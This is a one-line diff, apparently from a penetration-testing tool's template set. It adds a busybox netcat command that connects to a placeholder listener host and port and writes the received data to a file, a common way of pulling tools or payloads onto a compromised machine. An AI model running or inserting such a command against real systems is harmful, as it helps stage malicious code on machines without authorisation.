@@ -1,0 +1,1 @@
+busybox ${ncbin} ${lhost} ${port} > ${file}
